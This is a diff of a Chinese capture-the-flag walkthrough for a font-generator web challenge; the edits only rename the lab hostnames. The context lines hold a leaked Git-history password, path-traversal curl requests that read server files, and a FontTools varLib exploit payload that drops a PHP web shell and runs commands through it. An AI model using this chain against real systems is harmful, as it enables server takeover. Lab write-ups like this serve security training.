@@ -4,13 +4,13 @@
 
 本 Challenge 只考察 Web 侧字体生成与客户交付流程。两个虚拟主机分别提供公开字体生成器和客户 Portal：
 
-- `http://variatype.test/`：字体生成器。
-- `http://portal.variatype.test/`：客户验证门户。
+- `http://variatype.ttp/`：字体生成器。
+- `http://portal.variatype.ttp/`：客户验证门户。
 
 先将两个主机名都解析到靶机地址：
 
 ~~~text
-<TARGET_IP> variatype.test portal.variatype.test
+<TARGET_IP> variatype.ttp portal.variatype.ttp
 ~~~
 
 ## Git 历史凭据
@@ -18,7 +18,7 @@
 Portal 的 Git 元数据可匿名克隆。检查认证文件历史：
 
 ~~~bash
-$ git clone http://portal.variatype.test/.git portal-source
+$ git clone http://portal.variatype.ttp/.git portal-source
 $ git -C portal-source log --all -p -- auth.php
 +    'gitbot' => 'MossyHarborSilverJuniperOrbitQuartz'
 ~~~
@@ -40,11 +40,11 @@ $filepath = __DIR__ . '/files/' . $file;
 ~~~bash
 $ curl -sS -b cookies.txt --get \
   --data-urlencode 'f=....//....//....//....//....//etc/nginx/sites-available/default' \
-  http://portal.variatype.test/download.php
+  http://portal.variatype.ttp/download.php
 
 $ curl -sS -b cookies.txt --get \
   --data-urlencode 'f=....//....//....//....//....//opt/variatype/app.py' \
-  http://portal.variatype.test/download.php
+  http://portal.variatype.ttp/download.php
 ~~~
 
 应用源码显示，字体生成器调用 FontTools 4.50.0 的 `varLib` CLI 处理 DesignSpace，并将结果写入 Portal 可访问的共享目录。
@@ -57,7 +57,7 @@ CVE-2025-66034 影响 FontTools 4.60.2 之前的相关版本。受影响的 `var
 
 ~~~xml
 <variable-font name="VariaType"
-               filename="/var/www/portal.variatype.test/public/variatype-shell.php">
+               filename="/var/www/portal.variatype.ttp/public/variatype-shell.php">
   <axis-subsets><axis-subset name="Weight"/></axis-subsets>
 </variable-font>
 <labelname xml:lang="en"><![CDATA[
@@ -67,7 +67,7 @@ VariaType output: <?php echo shell_exec($_REQUEST["cmd"]);?>]]]]><![CDATA[>]]></
 上传时仍需提供有效且兼容的 TTF/OTF master fonts。生成完成后访问 PHP 文件，检查处理请求的系统身份：
 
 ~~~bash
-$ curl -sS -d 'cmd=id' http://portal.variatype.test/variatype-shell.php
+$ curl -sS -d 'cmd=id' http://portal.variatype.ttp/variatype-shell.php
 VariaType output: uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ~~~
 
